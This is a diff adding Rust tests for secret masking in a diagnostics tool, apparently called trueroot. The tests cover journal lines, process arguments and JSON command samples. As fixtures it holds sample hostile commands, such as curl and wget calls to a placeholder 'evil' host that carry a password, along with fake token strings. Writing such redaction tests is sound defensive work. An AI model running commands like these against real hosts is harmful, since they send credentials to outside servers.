@@ -103,6 +103,7 @@ impl Fixture {
             journalctl: self.script("journalctl", "echo 'a journal line'"),
             systemctl: self.script("systemctl", "echo \"$1\""),
             tool_limit: Duration::from_secs(20),
+            args_limit: Duration::from_secs(20),
             programs: || Ok(vec![(7, "trueroot_\u{1b}x".into())]),
         }
     }
@@ -1085,6 +1086,13 @@ fn forms_in_text() -> Vec<String> {
         "https://h/x?key=SEKRET",
         "https://h/x?a=1&code=SEKRET&b=2",
         "postgres://u:SEC/SEKRET@h/db",
+        "AUTH_TOKEN=Bearer SEKRETabcdefghijklmnop",
+        "API_TOKEN=Basic SEKRETabcdefghi=",
+        "API_TOKEN=\"Bearer SEKRETabcdefghijklmnop\"",
+        "X-Auth-Token: Bearer SEKRETabcdefghijklmnop",
+        "{\"token\": \"Bearer SEKRETabcdefghijklmnop\"}",
+        "sent Bearer SEKRETshort1",
+        "password=ab\"SEKRET",
     ]
     .map(str::to_owned)
     .into();
@@ -1229,7 +1237,16 @@ fn a_private_key_across_journal_lines_is_masked_wherever_it_is_cut() {
         // Bare, every line with a prefix, and as journalctl prints one
         // entry of many lines.
         let indent = " ".repeat(PREFIX.len());
-        for (first, next) in [("", ""), (PREFIX, PREFIX), (PREFIX, indent.as_str())] {
+        let after = |s: &str| format!("{PREFIX}{s}");
+        let (info, dash, number) = (after("INFO "), after("- "), after("12 "));
+        for (first, next) in [
+            ("", ""),
+            (PREFIX, PREFIX),
+            (PREFIX, indent.as_str()),
+            (&info, &info),
+            (&dash, &dash),
+            (&number, &number),
+        ] {
             // Nothing is before a key cut at its start.
             let mut text = String::new();
             if part.start == 0 {
@@ -1336,4 +1353,149 @@ fn an_ordinary_journal_is_left_as_it_was() {
                                       /var/lib/trueroot/store/events-2026-12-20.db
 ";
     assert_eq!(journal_of(text), text);
+}
+
+/// Text whose masking once took time quadratic in its length.
+#[test]
+fn slow_arguments_cannot_hide_other_processes() {
+    let fill = |s: &str| s.repeat(FILE_CAP as usize / s.len());
+    for (what, args) in [
+        ("assignments", vec![fill("-b\";PASS=")]),
+        ("programs", vec!["7z".to_owned(); FILE_CAP as usize / 3]),
+        ("quotes", vec![fill("://\\\"password")]),
+        ("phrases", vec![fill("password=x;")]),
+        ("open quotes", vec![fill("password='x\\' ")]),
+    ] {
+        let f = Fixture::new();
+        let mut args: Vec<&str> = args.iter().map(String::as_str).collect();
+        args.insert(0, "/bin/evil");
+        for pid in 100..105 {
+            f.process(pid, "evil", 1, &args);
+        }
+        f.process(999, "evil", 1, &["/tmp/evil"]);
+        let d = one(f.ctx(), "processes");
+        assert_eq!(d.status, "ok", "{what}: {:?} {:?}", d.error, d.notes);
+        assert_eq!(lines(&d).last().unwrap()["args"][0], "/tmp/evil", "{what}");
+    }
+}
+
+#[test]
+fn processes_past_the_time_for_masking_are_listed_without_arguments() {
+    let f = Fixture::new();
+    f.process(100, "a", 1, &["/bin/a", "x"]);
+    f.process(101, "b", 1, &["/bin/b", "x"]);
+    let mut c = f.ctx();
+    c.args_limit = Duration::ZERO;
+    let d = one(c, "processes");
+    let v = lines(&d);
+    assert_eq!(v.last().unwrap()["comm"], "b");
+    // Not `[]`, which is a kernel thread's.
+    assert!(v.iter().all(|p| p["args"].is_null()), "{v:?}");
+    assert_eq!(d.status, "incomplete");
+    let note = format!("{} processes", v.len());
+    assert!(d.notes.iter().any(|n| n.contains(&note)), "{:?}", d.notes);
+}
+
+const ENTRY: &str = "2026-12-20T11:00:00+0000 trueroot[7]: ";
+
+/// A user can get such a line into the journal, for one in a file name.
+#[test]
+fn a_value_that_never_ends_does_not_hide_other_entries() {
+    for open in [
+        "/tmp/token={: denied",
+        "/tmp/token=\"\"\"",
+        "auth: {\"a\":1",
+    ] {
+        let mut text = String::new();
+        for i in 0..1010 {
+            text.push_str(&match i % 101 {
+                0 => format!("{ENTRY}WARN reading {open}\n"),
+                _ => format!("{ENTRY}INFO event {i} seen\n"),
+            });
+        }
+        let out = journal_of(&text);
+        let kept = out.lines().filter(|l| l.ends_with(" seen")).count();
+        assert_eq!(kept, 1000, "{open}");
+    }
+}
+
+#[test]
+fn a_value_open_at_the_limit_makes_the_section_incomplete() {
+    let f = Fixture::new();
+    let body = "  hidden\n".repeat(150);
+    f.write(
+        "journal.in",
+        format!("{ENTRY}token={{\n{body}{ENTRY}seen\n"),
+    );
+    let mut c = f.ctx();
+    c.journalctl = f.script("j", &format!("cat {}", f.path("journal.in").display()));
+    let d = one(c, "journal");
+    assert_eq!(d.status, "incomplete");
+    assert!(
+        d.notes.iter().any(|n| n.contains("no end")),
+        "{:?}",
+        d.notes
+    );
+}
+
+#[test]
+fn a_list_over_several_entries_is_masked_to_its_end() {
+    for (what, body) in [
+        (
+            "list",
+            "passwords = [\n  \"SEKRET\",\n  \"SEKRET ]\",\n  \"SEKRET\"\n]\n",
+        ),
+        (
+            "nested",
+            "credentials = {\na = { x = 1 }\nb = \"SEKRET\"\n}\n",
+        ),
+        (
+            "open at once",
+            "credentials = { a = {x=1},\nb = \"SEKRET\"\n}\n",
+        ),
+        (
+            "json",
+            "\"secret\": {\n\"a\": [1],\n\"b\": \"SEKRET\"\n},\n",
+        ),
+    ] {
+        for prefix in ["", ENTRY, &format!("{ENTRY}INFO ")] {
+            let text: String = format!("{body}kept 1\n")
+                .lines()
+                .map(|l| format!("{prefix}{l}\n"))
+                .collect();
+            let out = journal_of(&text);
+            assert!(!out.contains("SEKRET"), "{what} {prefix:?}:\n{out}");
+            assert!(out.contains("kept 1"), "{what} {prefix:?}:\n{out}");
+            assert!(out.lines().all(|l| l.starts_with(prefix)), "{out}");
+        }
+    }
+}
+
+#[test]
+fn a_key_with_text_after_its_lines_is_masked() {
+    let text: String = key()
+        .iter()
+        .enumerate()
+        .map(|(i, l)| format!("{ENTRY}{l} (line {i})\n"))
+        .collect();
+    let out = journal_of(&format!("{text}{ENTRY}INFO started tier=T2\n"));
+    // The last line of the body is too short to tell from a word.
+    assert!(!out.contains("Kp7Kp7Kp7"), "{out}");
+    assert!(out.ends_with("INFO started tier=T2\n"), "{out}");
+}
+
+/// The sample is a list of command lines, not one argument vector.
+#[test]
+fn a_command_in_a_burst_sample_does_not_hide_the_next() {
+    let v = clean_json(serde_json::json!({ "lineage": { "burst": { "sample": [
+        "sh -c 'id' --token",
+        "ls /root",
+        "curl --password SEKRET http://evil/a",
+        "PASSWORD=SEKRET wget http://evil/b",
+    ]}}}));
+    let s = v["lineage"]["burst"]["sample"].to_string();
+    assert!(!s.contains("SEKRET"), "{s}");
+    for kept in ["ls /root", "http://evil/a", "wget http://evil/b"] {
+        assert!(s.contains(kept), "{s}");
+    }
 }
